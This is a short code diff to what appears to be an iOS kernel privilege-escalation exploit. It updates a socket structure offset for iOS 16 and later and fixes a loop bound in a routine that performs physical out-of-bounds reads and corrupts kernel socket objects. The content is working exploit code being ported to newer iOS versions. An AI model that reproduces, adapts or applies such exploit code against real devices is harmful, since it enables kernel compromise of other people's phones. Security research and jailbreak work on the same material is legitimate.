@@ -15,8 +15,12 @@ void IOSurfacePrefetchPages(IOSurfaceRef surface);
 #define FAILURE(c) {fflush(stdout); sleep(2); exit(c);}
 #define PRINT_VAR(var) {printf(#var ": %#llx\n", var); fflush(stdout); sleep(2);}
 
+// iOS 16.0+ struct layouts (verified against rooootdev/lara
+// kexploit/offsets.m, which is the working 17.0-18.7.1 implementation).
+// The upstream opa334 defaults (0x40/0x228/0x150/0x18/0x28) are the 15.x
+// values; only so_usecount actually moved (0x228 -> 0x22c).
 #define OFFSET_PCB_SOCKET 0x40
-#define OFFSET_SOCKET_SO_COUNT 0x228
+#define OFFSET_SOCKET_SO_COUNT 0x22c
 #define OFFSET_ICMP6FILT (0x138 + 0x18)
 #define OFFSET_SO_PROTO 0x18
 #define OFFSET_PR_INPUT 0x28
@@ -637,9 +641,12 @@ void pe_v1(void)
 				FAILURE(0);
 			}
 			surface_mlock(searchMappingAddress, searchMappingSize);
-			mach_vm_offset_t seekingOffset = 0;
-			while (seekingOffset < searchMappingSize) {
-				kr = physical_oob_read_mo(memoryObject, seekingOffset, OOB_SIZE, OOB_OFFSET, readBuffer);
+		mach_vm_offset_t seekingOffset = 0;
+		// Never let seekingOffset + pcSize cross the end of the memory object:
+		// mach_vm_map() inside free_thread maps `pcSize` bytes at this object
+		// offset and returns KERN_INVALID_ARGUMENT past the last page.
+		while (seekingOffset + pcSize <= searchMappingSize) {
+			kr = physical_oob_read_mo(memoryObject, seekingOffset, OOB_SIZE, OOB_OFFSET, readBuffer);
 				if (kr == KERN_SUCCESS) {
 					if (find_and_corrupt_socket(memoryObject, seekingOffset, readBuffer, writeBuffer, targetInpGencntList, false) == KERN_SUCCESS) {
 						success = true;
